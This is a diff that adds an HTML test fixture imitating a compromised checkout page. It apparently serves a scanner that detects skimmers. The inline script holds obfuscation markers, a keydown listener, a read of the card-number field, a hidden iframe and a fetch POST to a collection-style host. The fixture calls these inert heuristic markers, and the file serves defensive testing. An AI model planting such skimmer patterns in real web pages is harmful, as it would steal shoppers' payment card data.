@@ -1,0 +1,24 @@
+<!doctype html>
+<html><head>
+<title>Compromised checkout (fixture)</title>
+<!-- Fixture reproducing the QuickFetch-class pattern:
+     no CSP, no SRI on third-party scripts, tag manager, and a hidden
+     skimmer block. Heuristic markers only — this is NOT working malware. -->
+<script src="https://www.googletagmanager.com/gtm.js?id=GTM-TEST"></script>
+<script src="https://tag.example-vendor.test/loader.js"></script>
+<script src="https://cdn.example-cdn.test/checkout.js"></script>
+</head><body>
+<script>
+// inline injected code: obfuscation + keylogger + form copying (fixture)
+var _0x = ["\x41\x42\x43"]; var s = atob("YWJj");
+document.addEventListener("keydown", function(e){ /* fixture */ });
+var f = document.getElementById("card-number");
+fetch("https://abc123collect.top/upload", {method:"POST", body: s});
+var ifr = document.createElement("iframe"); ifr.style.display = "none";
+</script>
+<form action="https://payments.example.test/charge" method="post">
+  <input name="cc-number" autocomplete="cc-number">
+  <input name="card-code" value="0000">
+  <button>Pay</button>
+</form>
+</body></html>
